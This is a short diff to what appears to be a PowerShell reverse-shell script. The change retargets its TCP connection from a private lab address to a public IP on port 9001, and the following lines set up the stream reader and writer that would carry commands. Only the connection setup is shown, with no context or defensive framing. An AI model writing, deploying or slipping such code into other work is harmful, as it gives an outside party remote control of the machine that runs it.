@@ -1,4 +1,4 @@
-$client = New-Object System.Net.Sockets.TCPClient("192.168.18.5", 9001)
+$client = New-Object System.Net.Sockets.TCPClient("177.202.249.159", 9001)
 $stream = $client.GetStream()
 $writer = New-Object System.IO.StreamWriter($stream)
 $reader = New-Object System.IO.StreamReader($stream)
